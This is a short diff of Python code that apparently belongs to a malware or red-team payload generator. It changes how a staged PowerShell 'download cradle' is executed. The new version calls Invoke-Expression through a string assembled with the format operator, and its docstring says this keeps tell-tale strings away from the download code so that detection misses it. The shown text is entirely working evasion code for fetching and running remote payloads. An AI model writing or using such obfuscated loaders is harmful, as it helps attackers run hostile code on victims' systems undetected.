@@ -526,13 +526,12 @@ def _obfuscate_cradle_download(url):
 def _obfuscate_cradle_execute(download_expr):
     """Wrap a download expression in an obfuscated execution sink.
 
-    Uses [scriptblock]::Create via a variable to avoid literal
-    scriptblock::Create appearing next to the download pattern.
+    Uses Invoke-Expression via format-operator alias to avoid literal
+    IEX or Invoke-Expression appearing next to the download pattern.
     The download expression contains semicolons between statements,
-    so it must be wrapped in $() to form a valid subexpression
-    inside the method call parentheses.
+    so it must be wrapped in $() to form a valid subexpression.
     """
-    return f"$s=[scriptblock];$s::Create($({download_expr})).Invoke()"
+    return f"& ('{'{'}0{'}'}{{1}}'-f'Invoke-Exp','ression') $({download_expr})"
 
 
 def _generate_stage0(stage1_url):
